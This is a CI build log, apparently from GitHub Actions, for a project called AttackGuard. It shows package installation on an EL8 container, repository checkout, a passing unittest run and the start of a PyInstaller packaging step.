+2026-12-08T10:58:58.0090854Z   Verifying        : perl-TermReadKey-2.37-7.el8.x86_64                  24/113 
+2026-12-08T10:58:58.0091332Z   Verifying        : perl-libnet-3.11-3.el8.noarch                       25/113 
+2026-12-08T10:58:58.0091792Z   Verifying        : perl-srpm-macros-1-25.el8.noarch                    26/113 
+2026-12-08T10:58:58.0092303Z   Verifying        : python-rpm-macros-3-45.el8.noarch                   27/113 
+2026-12-08T10:58:58.0092791Z   Verifying        : python-srpm-macros-3-45.el8.noarch                  28/113 
+2026-12-08T10:58:58.0093289Z   Verifying        : python3-rpm-macros-3-45.el8.noarch                  29/113 
+2026-12-08T10:58:58.0093816Z   Verifying        : python3.12-3.12.16-2.el8_10.x86_64                  30/113 
+2026-12-08T10:58:58.0094375Z   Verifying        : python3.12-libs-3.12.16-2.el8_10.x86_64             31/113 
+2026-12-08T10:58:58.0094872Z   Verifying        : python3.12-pip-23.2.1-4.el8.noarch                  32/113 
+2026-12-08T10:58:58.0095377Z   Verifying        : python3.12-pip-wheel-23.2.1-4.el8.noarch            33/113 
+2026-12-08T10:58:58.0095861Z   Verifying        : python3.12-setuptools-68.2.2-5.el8_10.noarch        34/113 
+2026-12-08T10:58:58.0096350Z   Verifying        : qt5-srpm-macros-5.15.3-1.el8_10.noarch              35/113 
+2026-12-08T10:58:58.0096833Z   Verifying        : redhat-rpm-config-131-1.el8.noarch                  36/113 
+2026-12-08T10:58:58.0097348Z   Verifying        : rpm-build-4.14.3-34.el8_10.x86_64                   37/113 
+2026-12-08T10:58:58.0097847Z   Verifying        : rust-srpm-macros-5-2.el8.noarch                     38/113 
+2026-12-08T10:58:58.0098473Z   Verifying        : zstd-1.4.4-1.el8.x86_64                             39/113 
+2026-12-08T10:58:58.0098927Z   Verifying        : bzip2-1.0.6-28.el8_10.x86_64                        40/113 
+2026-12-08T10:58:58.0099376Z   Verifying        : cpio-2.12-11.el8.x86_64                             41/113 
+2026-12-08T10:58:58.0099852Z   Verifying        : diffutils-3.6-6.el8.x86_64                          42/113 
+2026-12-08T10:58:58.0100378Z   Verifying        : elfutils-0.190-2.el8.x86_64                         43/113 
+2026-12-08T10:58:58.0100876Z   Verifying        : elfutils-debuginfod-client-0.190-2.el8.x86_64       44/113 
+2026-12-08T10:58:58.0101367Z   Verifying        : emacs-filesystem-1:26.1-15.el8_10.5.noarch          45/113 
+2026-12-08T10:58:58.0101816Z   Verifying        : file-5.33-26.el8.x86_64                             46/113 
+2026-12-08T10:58:58.0102299Z   Verifying        : findutils-1:4.6.0-24.el8_10.x86_64                  47/113 
+2026-12-08T10:58:58.0102788Z   Verifying        : glibc-gconv-extra-2.28-251.el8_10.2.x86_64          48/113 
+2026-12-08T10:58:58.0103263Z   Verifying        : groff-base-1.22.3-18.el8.x86_64                     49/113 
+2026-12-08T10:58:58.0103747Z   Verifying        : libbabeltrace-1.5.4-4.el8.x86_64                    50/113 
+2026-12-08T10:58:58.0104239Z   Verifying        : libedit-3.1-23.20170329cvs.el8.x86_64               51/113 
+2026-12-08T10:58:58.0104743Z   Verifying        : libpkgconf-1.4.2-1.el8.x86_64                       52/113 
+2026-12-08T10:58:58.0105364Z   Verifying        : libtool-ltdl-2.4.6-25.el8.x86_64                    53/113 
+2026-12-08T10:58:58.0105844Z   Verifying        : ncurses-6.1-10.20180224.el8.x86_64                  54/113 
+2026-12-08T10:58:58.0106317Z   Verifying        : openssh-8.0p1-35.el8_10.x86_64                      55/113 
+2026-12-08T10:58:58.0106796Z   Verifying        : openssh-clients-8.0p1-35.el8_10.x86_64              56/113 
+2026-12-08T10:58:58.0107719Z   Verifying        : openssl-1:1.1.1k-12.el8_9.x86_64                    57/113 
+2026-12-08T10:58:58.0108381Z   Verifying        : patch-2.7.6-12.el8_10.x86_64                        58/113 
+2026-12-08T10:58:58.0108875Z   Verifying        : perl-Carp-1.42-396.el8.noarch                       59/113 
+2026-12-08T10:58:58.0109352Z   Verifying        : perl-Data-Dumper-2.167-399.el8.x86_64               60/113 
+2026-12-08T10:58:58.0109824Z   Verifying        : perl-Encode-4:2.97-3.el8.x86_64                     61/113 
+2026-12-08T10:58:58.0110304Z   Verifying        : perl-Errno-1.28-423.el8_10.1.x86_64                 62/113 
+2026-12-08T10:58:58.0110813Z   Verifying        : perl-Exporter-5.72-396.el8.noarch                   63/113 
+2026-12-08T10:58:58.0111426Z   Verifying        : perl-File-Path-2.15-2.el8.noarch                    64/113 
+2026-12-08T10:58:58.0111919Z   Verifying        : perl-File-Temp-0.230.600-1.el8.noarch               65/113 
+2026-12-08T10:58:58.0112403Z   Verifying        : perl-Getopt-Long-1:2.50-4.el8.noarch                66/113 
+2026-12-08T10:58:58.0112930Z   Verifying        : perl-HTTP-Tiny-0.074-3.el8.noarch                   67/113 
+2026-12-08T10:58:58.0113500Z   Verifying        : perl-IO-1.38-423.el8_10.1.x86_64                    68/113 
+2026-12-08T10:58:58.0113972Z   Verifying        : perl-MIME-Base64-3.15-396.el8.x86_64                69/113 
+2026-12-08T10:58:58.0114474Z   Verifying        : perl-PathTools-3.74-1.el8.x86_64                    70/113 
+2026-12-08T10:58:58.0114968Z   Verifying        : perl-Pod-Escapes-1:1.07-395.el8.noarch              71/113 
+2026-12-08T10:58:58.0115504Z   Verifying        : perl-Pod-Perldoc-3.28-396.el8.noarch                72/113 
+2026-12-08T10:58:58.0115983Z   Verifying        : perl-Pod-Simple-1:3.35-395.el8.noarch               73/113 
+2026-12-08T10:58:58.0116458Z   Verifying        : perl-Pod-Usage-4:1.69-395.el8.noarch                74/113 
+2026-12-08T10:58:58.0116949Z   Verifying        : perl-Scalar-List-Utils-3:1.49-2.el8.x86_64          75/113 
+2026-12-08T10:58:58.0117420Z   Verifying        : perl-Socket-4:2.027-3.el8.x86_64                    76/113 
+2026-12-08T10:58:58.0118046Z   Verifying        : perl-Storable-1:3.11-3.el8.x86_64                   77/113 
+2026-12-08T10:58:58.0118575Z   Verifying        : perl-Term-ANSIColor-4.06-396.el8.noarch             78/113 
+2026-12-08T10:58:58.0119076Z   Verifying        : perl-Term-Cap-1.17-395.el8.noarch                   79/113 
+2026-12-08T10:58:58.0119580Z   Verifying        : perl-Text-ParseWords-3.30-395.el8.noarch            80/113 
+2026-12-08T10:58:58.0120078Z   Verifying        : perl-Text-Tabs+Wrap-2013.0523-395.el8.noarch        81/113 
+2026-12-08T10:58:58.0120597Z   Verifying        : perl-Time-Local-1:1.280-1.el8.noarch                82/113 
+2026-12-08T10:58:58.0121062Z   Verifying        : perl-URI-1.73-4.el8_10.noarch                       83/113 
+2026-12-08T10:58:58.0121528Z   Verifying        : perl-Unicode-Normalize-1.25-396.el8.x86_64          84/113 
+2026-12-08T10:58:58.0122071Z   Verifying        : perl-constant-1.33-396.el8.noarch                   85/113 
+2026-12-08T10:58:58.0122548Z   Verifying        : perl-interpreter-4:5.26.3-423.el8_10.1.x86_64       86/113 
+2026-12-08T10:58:58.0123053Z   Verifying        : perl-libs-4:5.26.3-423.el8_10.1.x86_64              87/113 
+2026-12-08T10:58:58.0123524Z   Verifying        : perl-macros-4:5.26.3-423.el8_10.1.x86_64            88/113 
+2026-12-08T10:58:58.0123953Z   Verifying        : perl-parent-1:0.237-1.el8.noarch                    89/113 
+2026-12-08T10:58:58.0124350Z   Verifying        : perl-podlators-4.11-1.el8.noarch                    90/113 
+2026-12-08T10:58:58.0124778Z   Verifying        : perl-threads-1:2.21-2.el8.x86_64                    91/113 
+2026-12-08T10:58:58.0125195Z   Verifying        : perl-threads-shared-1.58-2.el8.x86_64               92/113 
+2026-12-08T10:58:58.0125562Z   Verifying        : pkgconf-1.4.2-1.el8.x86_64                          93/113 
+2026-12-08T10:58:58.0125910Z   Verifying        : pkgconf-m4-1.4.2-1.el8.noarch                       94/113 
+2026-12-08T10:58:58.0126295Z   Verifying        : pkgconf-pkg-config-1.4.2-1.el8.x86_64               95/113 
+2026-12-08T10:58:58.0126659Z   Verifying        : unzip-6.0-48.el8_10.x86_64                          96/113 
+2026-12-08T10:58:58.0127014Z   Verifying        : xz-5.2.4-4.el8_6.x86_64                             97/113 
+2026-12-08T10:58:58.0127364Z   Verifying        : zip-3.0-23.el8.x86_64                               98/113 
+2026-12-08T10:58:58.0127725Z   Verifying        : dpkg-1.20.9-4.el8.x86_64                            99/113 
+2026-12-08T10:58:58.0128261Z   Verifying        : expat-2.5.0-10.el8_10.x86_64                       100/113 
+2026-12-08T10:58:58.0128636Z   Verifying        : expat-2.2.5-13.el8_10.x86_64                       101/113 
+2026-12-08T10:58:58.0128984Z   Verifying        : gzip-1.9-15.el8_10.x86_64                          102/113 
+2026-12-08T10:58:58.0129337Z   Verifying        : gzip-1.9-13.el8_5.x86_64                           103/113 
+2026-12-08T10:58:58.0129704Z   Verifying        : python3-rpm-4.14.3-34.el8_10.x86_64                104/113 
+2026-12-08T10:58:58.0130215Z   Verifying        : python3-rpm-4.14.3-31.el8.x86_64                   105/113 
+2026-12-08T10:58:58.0130615Z   Verifying        : rpm-4.14.3-34.el8_10.x86_64                        106/113 
+2026-12-08T10:58:58.0130960Z   Verifying        : rpm-4.14.3-31.el8.x86_64                           107/113 
+2026-12-08T10:58:58.0131319Z   Verifying        : rpm-build-libs-4.14.3-34.el8_10.x86_64             108/113 
+2026-12-08T10:58:58.0131693Z   Verifying        : rpm-build-libs-4.14.3-31.el8.x86_64                109/113 
+2026-12-08T10:58:58.0132063Z   Verifying        : rpm-libs-4.14.3-34.el8_10.x86_64                   110/113 
+2026-12-08T10:58:58.0132433Z   Verifying        : rpm-libs-4.14.3-31.el8.x86_64                      111/113 
+2026-12-08T10:58:58.0132769Z   Verifying        : tar-2:1.30-13.el8_10.x86_64                        112/113 
+2026-12-08T10:58:58.0978689Z   Verifying        : tar-2:1.30-9.el8.x86_64                            113/113 
+2026-12-08T10:58:58.0979382Z 
+2026-12-08T10:58:58.0979538Z Upgraded:
+2026-12-08T10:58:58.0979931Z   expat-2.5.0-10.el8_10.x86_64              gzip-1.9-15.el8_10.x86_64          
+2026-12-08T10:58:58.0980474Z   python3-rpm-4.14.3-34.el8_10.x86_64       rpm-4.14.3-34.el8_10.x86_64        
+2026-12-08T10:58:58.0980970Z   rpm-build-libs-4.14.3-34.el8_10.x86_64    rpm-libs-4.14.3-34.el8_10.x86_64   
+2026-12-08T10:58:58.0981423Z   tar-2:1.30-13.el8_10.x86_64              
+2026-12-08T10:58:58.0981774Z Installed:
+2026-12-08T10:58:58.0982095Z   bzip2-1.0.6-28.el8_10.x86_64                                                  
+2026-12-08T10:58:58.0982463Z   cpio-2.12-11.el8.x86_64                                                       
+2026-12-08T10:58:58.0982821Z   diffutils-3.6-6.el8.x86_64                                                    
+2026-12-08T10:58:58.0983167Z   dpkg-1.20.9-4.el8.x86_64                                                      
+2026-12-08T10:58:58.0983513Z   dwz-0.12-10.el8.x86_64                                                        
+2026-12-08T10:58:58.0983874Z   efi-srpm-macros-3-3.el8.noarch                                                
+2026-12-08T10:58:58.0984286Z   elfutils-0.190-2.el8.x86_64                                                   
+2026-12-08T10:58:58.0984677Z   elfutils-debuginfod-client-0.190-2.el8.x86_64                                 
+2026-12-08T10:58:58.0985139Z   emacs-filesystem-1:26.1-15.el8_10.5.noarch                                    
+2026-12-08T10:58:58.0985728Z   file-5.33-26.el8.x86_64                                                       
+2026-12-08T10:58:58.0986095Z   findutils-1:4.6.0-24.el8_10.x86_64                                            
+2026-12-08T10:58:58.0986434Z   gc-7.6.4-3.el8.x86_64                                                         
+2026-12-08T10:58:58.0986790Z   gdb-headless-8.2-20.1.el8_10.x86_64                                           
+2026-12-08T10:58:58.0987169Z   ghc-srpm-macros-1.4.2-7.el8.noarch                                            
+2026-12-08T10:58:58.0987544Z   git-2.43.7-2.el8_10.x86_64                                                    
+2026-12-08T10:58:58.0988048Z   git-core-2.43.7-2.el8_10.x86_64                                               
+2026-12-08T10:58:58.0988463Z   git-core-doc-2.43.7-2.el8_10.noarch                                           
+2026-12-08T10:58:58.0988848Z   glibc-gconv-extra-2.28-251.el8_10.2.x86_64                                    
+2026-12-08T10:58:58.0989230Z   go-srpm-macros-2-17.el8.noarch                                                
+2026-12-08T10:58:58.0989607Z   groff-base-1.22.3-18.el8.x86_64                                               
+2026-12-08T10:58:58.0990019Z   guile-5:2.0.14-7.el8.x86_64                                                   
+2026-12-08T10:58:58.0990356Z   libatomic_ops-7.6.2-3.el8.x86_64                                              
+2026-12-08T10:58:58.0990745Z   libbabeltrace-1.5.4-4.el8.x86_64                                              
+2026-12-08T10:58:58.0991239Z   libedit-3.1-23.20170329cvs.el8.x86_64                                         
+2026-12-08T10:58:58.0991706Z   libipt-1.6.1-8.el8.x86_64                                                     
+2026-12-08T10:58:58.0992079Z   libpkgconf-1.4.2-1.el8.x86_64                                                 
+2026-12-08T10:58:58.0992426Z   libtool-ltdl-2.4.6-25.el8.x86_64                                              
+2026-12-08T10:58:58.0992809Z   mpdecimal-2.5.1-3.el8.x86_64                                                  
+2026-12-08T10:58:58.0993172Z   ncurses-6.1-10.20180224.el8.x86_64                                            
+2026-12-08T10:58:58.0993551Z   ocaml-srpm-macros-5-4.el8.noarch                                              
+2026-12-08T10:58:58.0993967Z   openblas-srpm-macros-2-2.el8.noarch                                           
+2026-12-08T10:58:58.0994351Z   openssh-8.0p1-35.el8_10.x86_64                                                
+2026-12-08T10:58:58.0994731Z   openssh-clients-8.0p1-35.el8_10.x86_64                                        
+2026-12-08T10:58:58.0995101Z   openssl-1:1.1.1k-12.el8_9.x86_64                                              
+2026-12-08T10:58:58.0995444Z   patch-2.7.6-12.el8_10.x86_64                                                  
+2026-12-08T10:58:58.0995826Z   perl-Carp-1.42-396.el8.noarch                                                 
+2026-12-08T10:58:58.0996196Z   perl-Data-Dumper-2.167-399.el8.x86_64                                         
+2026-12-08T10:58:58.0996580Z   perl-Digest-1.17-395.el8.noarch                                               
+2026-12-08T10:58:58.0996981Z   perl-Digest-MD5-2.55-396.el8.x86_64                                           
+2026-12-08T10:58:58.0997343Z   perl-Encode-4:2.97-3.el8.x86_64                                               
+2026-12-08T10:58:58.0997721Z   perl-Errno-1.28-423.el8_10.1.x86_64                                           
+2026-12-08T10:58:58.0998230Z   perl-Error-1:0.17025-2.el8.noarch                                             
+2026-12-08T10:58:58.0998610Z   perl-Exporter-5.72-396.el8.noarch                                             
+2026-12-08T10:58:58.0998987Z   perl-File-Path-2.15-2.el8.noarch                                              
+2026-12-08T10:58:58.0999354Z   perl-File-Temp-0.230.600-1.el8.noarch                                         
+2026-12-08T10:58:58.0999800Z   perl-Getopt-Long-1:2.50-4.el8.noarch                                          
+2026-12-08T10:58:58.1000160Z   perl-Git-2.43.7-2.el8_10.noarch                                               
+2026-12-08T10:58:58.1000594Z   perl-HTTP-Tiny-0.074-3.el8.noarch                                             
+2026-12-08T10:58:58.1001002Z   perl-IO-1.38-423.el8_10.1.x86_64                                              
+2026-12-08T10:58:58.1001375Z   perl-IO-Socket-IP-0.39-5.el8.noarch                                           
+2026-12-08T10:58:58.1001795Z   perl-IO-Socket-SSL-2.066-4.module+el8.9.0+1517+e71a7a62.noarch                
+2026-12-08T10:58:58.1002188Z   perl-MIME-Base64-3.15-396.el8.x86_64                                          
+2026-12-08T10:58:58.1002631Z   perl-Mozilla-CA-20160104-7.module+el8.9.0+1521+0101edce.noarch                
+2026-12-08T10:58:58.1003032Z   perl-Net-SSLeay-1.88-2.module+el8.9.0+1517+e71a7a62.x86_64                    
+2026-12-08T10:58:58.1003425Z   perl-PathTools-3.74-1.el8.x86_64                                              
+2026-12-08T10:58:58.1003819Z   perl-Pod-Escapes-1:1.07-395.el8.noarch                                        
+2026-12-08T10:58:58.1004201Z   perl-Pod-Perldoc-3.28-396.el8.noarch                                          
+2026-12-08T10:58:58.1004574Z   perl-Pod-Simple-1:3.35-395.el8.noarch                                         
+2026-12-08T10:58:58.1004947Z   perl-Pod-Usage-4:1.69-395.el8.noarch                                          
+2026-12-08T10:58:58.1005352Z   perl-Scalar-List-Utils-3:1.49-2.el8.x86_64                                    
+2026-12-08T10:58:58.1005741Z   perl-Socket-4:2.027-3.el8.x86_64                                              
+2026-12-08T10:58:58.1006147Z   perl-Storable-1:3.11-3.el8.x86_64                                             
+2026-12-08T10:58:58.1006531Z   perl-Term-ANSIColor-4.06-396.el8.noarch                                       
+2026-12-08T10:58:58.1006919Z   perl-Term-Cap-1.17-395.el8.noarch                                             
+2026-12-08T10:58:58.1007308Z   perl-TermReadKey-2.37-7.el8.x86_64                                            
+2026-12-08T10:58:58.1007707Z   perl-Text-ParseWords-3.30-395.el8.noarch                                      
+2026-12-08T10:58:58.1008247Z   perl-Text-Tabs+Wrap-2013.0523-395.el8.noarch                                  
+2026-12-08T10:58:58.1008670Z   perl-Time-Local-1:1.280-1.el8.noarch                                          
+2026-12-08T10:58:58.1009054Z   perl-URI-1.73-4.el8_10.noarch                                                 
+2026-12-08T10:58:58.1009432Z   perl-Unicode-Normalize-1.25-396.el8.x86_64                                    
+2026-12-08T10:58:58.1009819Z   perl-constant-1.33-396.el8.noarch                                             
+2026-12-08T10:58:58.1010190Z   perl-interpreter-4:5.26.3-423.el8_10.1.x86_64                                 
+2026-12-08T10:58:58.1010540Z   perl-libnet-3.11-3.el8.noarch                                                 
+2026-12-08T10:58:58.1010913Z   perl-libs-4:5.26.3-423.el8_10.1.x86_64                                        
+2026-12-08T10:58:58.1011313Z   perl-macros-4:5.26.3-423.el8_10.1.x86_64                                      
+2026-12-08T10:58:58.1011738Z   perl-parent-1:0.237-1.el8.noarch                                              
+2026-12-08T10:58:58.1012118Z   perl-podlators-4.11-1.el8.noarch                                              
+2026-12-08T10:58:58.1012502Z   perl-srpm-macros-1-25.el8.noarch                                              
+2026-12-08T10:58:58.1012929Z   perl-threads-1:2.21-2.el8.x86_64                                              
+2026-12-08T10:58:58.1013315Z   perl-threads-shared-1.58-2.el8.x86_64                                         
+2026-12-08T10:58:58.1013696Z   pkgconf-1.4.2-1.el8.x86_64                                                    
+2026-12-08T10:58:58.1014112Z   pkgconf-m4-1.4.2-1.el8.noarch                                                 
+2026-12-08T10:58:58.1014497Z   pkgconf-pkg-config-1.4.2-1.el8.x86_64                                         
+2026-12-08T10:58:58.1014942Z   python-rpm-macros-3-45.el8.noarch                                             
+2026-12-08T10:58:58.1015423Z   python-srpm-macros-3-45.el8.noarch                                            
+2026-12-08T10:58:58.1015840Z   python3-rpm-macros-3-45.el8.noarch                                            
+2026-12-08T10:58:58.1016238Z   python3.12-3.12.16-2.el8_10.x86_64                                            
+2026-12-08T10:58:58.1016621Z   python3.12-libs-3.12.16-2.el8_10.x86_64                                       
+2026-12-08T10:58:58.1017064Z   python3.12-pip-23.2.1-4.el8.noarch                                            
+2026-12-08T10:58:58.1017464Z   python3.12-pip-wheel-23.2.1-4.el8.noarch                                      
+2026-12-08T10:58:58.1017870Z   python3.12-setuptools-68.2.2-5.el8_10.noarch                                  
+2026-12-08T10:58:58.1018414Z   qt5-srpm-macros-5.15.3-1.el8_10.noarch                                        
+2026-12-08T10:58:58.1018815Z   redhat-rpm-config-131-1.el8.noarch                                            
+2026-12-08T10:58:58.1019239Z   rpm-build-4.14.3-34.el8_10.x86_64                                             
+2026-12-08T10:58:58.1019622Z   rust-srpm-macros-5-2.el8.noarch                                               
+2026-12-08T10:58:58.1020029Z   unzip-6.0-48.el8_10.x86_64                                                    
+2026-12-08T10:58:58.1020393Z   xz-5.2.4-4.el8_6.x86_64                                                       
+2026-12-08T10:58:58.1020742Z   zip-3.0-23.el8.x86_64                                                         
+2026-12-08T10:58:58.1021310Z   zstd-1.4.4-1.el8.x86_64                                                       
+2026-12-08T10:58:58.1021535Z 
+2026-12-08T10:58:58.1021623Z Complete!
+2026-12-08T10:58:58.1824570Z ##[group]Run actions/checkout@v4
+2026-12-08T10:58:58.1824907Z with:
+2026-12-08T10:58:58.1825153Z   repository: hksit/AttackGuard
+2026-12-08T10:58:58.1826901Z   token: ***
+2026-12-08T10:58:58.1827111Z   ssh-strict: true
+2026-12-08T10:58:58.1827350Z   ssh-user: git
+2026-12-08T10:58:58.1827585Z   persist-credentials: true
+2026-12-08T10:58:58.1827847Z   clean: true
+2026-12-08T10:58:58.1828360Z   sparse-checkout-cone-mode: true
+2026-12-08T10:58:58.1828615Z   fetch-depth: 1
+2026-12-08T10:58:58.1828843Z   fetch-tags: false
+2026-12-08T10:58:58.1829072Z   show-progress: true
+2026-12-08T10:58:58.1829273Z   lfs: false
+2026-12-08T10:58:58.1829492Z   submodules: false
+2026-12-08T10:58:58.1829707Z   set-safe-directory: true
+2026-12-08T10:58:58.1829950Z   allow-unsafe-pr-checkout: false
+2026-12-08T10:58:58.1830218Z ##[endgroup]
+2026-12-08T10:58:58.1867809Z ##[command]/usr/bin/docker exec  c246066afd252a0600aee804497966d6319ae6f7698c9bc1242066bcf717f8e2 sh -c "cat /etc/*release | grep ^ID"
+2026-12-08T10:59:01.1286439Z Syncing repository: hksit/AttackGuard
+2026-12-08T10:59:01.1287580Z ##[group]Getting Git version info
+2026-12-08T10:59:01.1288119Z Working directory is '/__w/AttackGuard/AttackGuard'
+2026-12-08T10:59:01.1288632Z [command]/usr/bin/git version
+2026-12-08T10:59:01.1288981Z git version 2.43.7
+2026-12-08T10:59:01.1298161Z ##[endgroup]
+2026-12-08T10:59:01.1308217Z Temporarily overriding HOME='/__w/_temp/3193ff1e-3098-49c1-b41b-71705d70ae0c' before making global git config changes
+2026-12-08T10:59:01.1309018Z Adding repository directory to the temporary git global config as a safe directory
+2026-12-08T10:59:01.1311645Z [command]/usr/bin/git config --global --add safe.directory /__w/AttackGuard/AttackGuard
+2026-12-08T10:59:01.1343191Z Deleting the contents of '/__w/AttackGuard/AttackGuard'
+2026-12-08T10:59:01.1345592Z ##[group]Initializing the repository
+2026-12-08T10:59:01.1347678Z [command]/usr/bin/git init /__w/AttackGuard/AttackGuard
+2026-12-08T10:59:01.1372969Z hint: Using 'master' as the name for the initial branch. This default branch name
+2026-12-08T10:59:01.1373531Z hint: is subject to change. To configure the initial branch name to use in all
+2026-12-08T10:59:01.1374047Z hint: of your new repositories, which will suppress this warning, call:
+2026-12-08T10:59:01.1374621Z hint: 
+2026-12-08T10:59:01.1374951Z hint: 	git config --global init.defaultBranch <name>
+2026-12-08T10:59:01.1375926Z hint: 
+2026-12-08T10:59:01.1376335Z hint: Names commonly chosen instead of 'master' are 'main', 'trunk' and
+2026-12-08T10:59:01.1377176Z hint: 'development'. The just-created branch can be renamed via this command:
+2026-12-08T10:59:01.1377777Z hint: 
+2026-12-08T10:59:01.1378364Z hint: 	git branch -m <name>
+2026-12-08T10:59:01.1379011Z Initialized empty Git repository in /__w/AttackGuard/AttackGuard/.git/
+2026-12-08T10:59:01.1383670Z [command]/usr/bin/git remote add origin https://github.com/hksit/AttackGuard
+2026-12-08T10:59:01.1413139Z ##[endgroup]
+2026-12-08T10:59:01.1414202Z ##[group]Disabling automatic garbage collection
+2026-12-08T10:59:01.1414843Z [command]/usr/bin/git config --local gc.auto 0
+2026-12-08T10:59:01.1437562Z ##[endgroup]
+2026-12-08T10:59:01.1438543Z ##[group]Setting up auth
+2026-12-08T10:59:01.1441631Z [command]/usr/bin/git config --local --name-only --get-regexp core\.sshCommand
+2026-12-08T10:59:01.1463959Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :"
+2026-12-08T10:59:01.1705604Z [command]/usr/bin/git config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+2026-12-08T10:59:01.1732448Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :"
+2026-12-08T10:59:01.1994785Z [command]/usr/bin/git config --local --name-only --get-regexp ^includeIf\.gitdir:
+2026-12-08T10:59:01.2017327Z [command]/usr/bin/git submodule foreach --recursive git config --local --show-origin --name-only --get-regexp remote.origin.url
+2026-12-08T10:59:01.2268541Z [command]/usr/bin/git config --local http.https://github.com/.extraheader AUTHORIZATION: basic ***
+2026-12-08T10:59:01.2296409Z ##[endgroup]
+2026-12-08T10:59:01.2296970Z ##[group]Fetching the repository
+2026-12-08T10:59:01.2309518Z [command]/usr/bin/git -c protocol.version=2 fetch --no-tags --prune --no-recurse-submodules --depth=1 origin +c4e3d483582b54435593dd599a9ef70afdd794de:refs/remotes/origin/main
+2026-12-08T10:59:01.8099445Z From https://github.com/hksit/AttackGuard
+2026-12-08T10:59:01.8099904Z  * [new ref]         c4e3d483582b54435593dd599a9ef70afdd794de -> origin/main
+2026-12-08T10:59:01.8119745Z ##[endgroup]
+2026-12-08T10:59:01.8120306Z ##[group]Determining the checkout info
+2026-12-08T10:59:01.8120889Z ##[endgroup]
+2026-12-08T10:59:01.8121402Z [command]/usr/bin/git sparse-checkout disable
+2026-12-08T10:59:01.8151370Z [command]/usr/bin/git config --local --unset-all extensions.worktreeConfig
+2026-12-08T10:59:01.8173289Z ##[group]Checking out the ref
+2026-12-08T10:59:01.8175739Z [command]/usr/bin/git checkout --progress --force -B main refs/remotes/origin/main
+2026-12-08T10:59:01.8384822Z Switched to a new branch 'main'
+2026-12-08T10:59:01.8389807Z branch 'main' set up to track 'origin/main'.
+2026-12-08T10:59:01.8390964Z ##[endgroup]
+2026-12-08T10:59:01.8416579Z [command]/usr/bin/git log -1 --format=%H
+2026-12-08T10:59:01.8436155Z c4e3d483582b54435593dd599a9ef70afdd794de
+2026-12-08T10:59:01.8564640Z ##[group]Run python3.12 -m unittest discover -s tests
+2026-12-08T10:59:01.8564990Z [36;1mpython3.12 -m unittest discover -s tests[0m
+2026-12-08T10:59:01.8565361Z shell: sh -e {0}
+2026-12-08T10:59:01.8565593Z ##[endgroup]
+2026-12-08T10:59:01.9804169Z ...../__w/AttackGuard/AttackGuard/tests/test_attackguard.py:106: ResourceWarning: unclosed file <_io.TextIOWrapper name='/tmp/tmpkxb_myot/f.conf' mode='w' encoding='utf-8'>
+2026-12-08T10:59:01.9804906Z   open(p, "w").write("a")
+2026-12-08T10:59:01.9805252Z ResourceWarning: Enable tracemalloc to get the object allocation traceback
+2026-12-08T10:59:01.9847256Z /__w/AttackGuard/AttackGuard/tests/test_attackguard.py:110: ResourceWarning: unclosed file <_io.TextIOWrapper name='/tmp/tmpkxb_myot/f.conf' mode='w' encoding='utf-8'>
+2026-12-08T10:59:01.9848342Z   open(p, "w").write("b")
+2026-12-08T10:59:01.9848680Z ResourceWarning: Enable tracemalloc to get the object allocation traceback
+2026-12-08T10:59:02.5027564Z ......../usr/lib64/python3.12/unittest/case.py:589: ResourceWarning: unclosed <socket.socket fd=4, family=2, type=1, proto=0, laddr=('127.0.0.1', 45843)>
+2026-12-08T10:59:02.5028409Z   if method() is not None:
+2026-12-08T10:59:02.5028735Z ResourceWarning: Enable tracemalloc to get the object allocation traceback
+2026-12-08T10:59:02.5098786Z .............
+2026-12-08T10:59:02.5099233Z ----------------------------------------------------------------------
+2026-12-08T10:59:02.5099642Z Ran 26 tests in 0.532s
+2026-12-08T10:59:02.5099835Z 
+2026-12-08T10:59:02.5099969Z OK
+2026-12-08T10:59:02.5100249Z AttackGuard dashboard: http://127.0.0.1:0/
+2026-12-08T10:59:02.5300723Z ##[group]Run python3.12 -m pip install pyinstaller && python3.12 -m PyInstaller packaging/attackguard.spec --noconfirm
+2026-12-08T10:59:02.5301744Z [36;1mpython3.12 -m pip install pyinstaller && python3.12 -m PyInstaller packaging/attackguard.spec --noconfirm[0m
+2026-12-08T10:59:02.5302484Z shell: sh -e {0}
+2026-12-08T10:59:02.5302785Z ##[endgroup]
+2026-12-08T10:59:02.7569741Z WARNING: The directory '/github/home/.cache/pip' or its parent directory is not owned or is not writable by the current user. The cache has been disabled. Check the permissions and owner of that directory. If executing pip with sudo, you should use sudo's -H flag.
+2026-12-08T10:59:02.8649062Z Collecting pyinstaller
+2026-12-08T10:59:02.8650979Z   Obtaining dependency information for pyinstaller from https://files.pythonhosted.org/packages/7b/b6/dd21d61fc5e25377be24eabf13e99e4e46548a5abe2bf7b15d8b3d9cc74a/pyinstaller-6.22.3-py3-none-manylinux2014_x86_64.whl.metadata
+2026-12-08T10:59:02.8999084Z   Downloading pyinstaller-6.22.3-py3-none-manylinux2014_x86_64.whl.metadata (8.5 kB)
+2026-12-08T10:59:02.9320006Z Collecting altgraph (from pyinstaller)
+2026-12-08T10:59:02.9321499Z   Obtaining dependency information for altgraph from https://files.pythonhosted.org/packages/a9/ba/000a1996d4308bc65120167c21241a3b205464a2e0b58deda26ae8ac21d1/altgraph-0.17.5-py2.py3-none-any.whl.metadata
+2026-12-08T10:59:02.9415099Z   Downloading altgraph-0.17.5-py2.py3-none-any.whl.metadata (7.5 kB)
+2026-12-08T10:59:02.9643197Z Collecting packaging>=22.0 (from pyinstaller)
+2026-12-08T10:59:02.9644138Z   Obtaining dependency information for packaging>=22.0 from https://files.pythonhosted.org/packages/ba/7b/5504f91c9c2733f693d7759e50ede5d27119d4da7e5836c46d3b5ff81d56/packaging-26.4-py3-none-any.whl.metadata
+2026-12-08T10:59:02.9734172Z   Downloading packaging-26.4-py3-none-any.whl.metadata (3.5 kB)
+2026-12-08T10:59:02.9985647Z Collecting pyinstaller-hooks-contrib>=2026.7 (from pyinstaller)
+2026-12-08T10:59:02.9986795Z   Obtaining dependency information for pyinstaller-hooks-contrib>=2026.7 from https://files.pythonhosted.org/packages/7d/4b/999373355238e75063445b3ac917c03047a4e9ced0e9d470180553a0c250/pyinstaller_hooks_contrib-2026.11-py3-none-any.whl.metadata
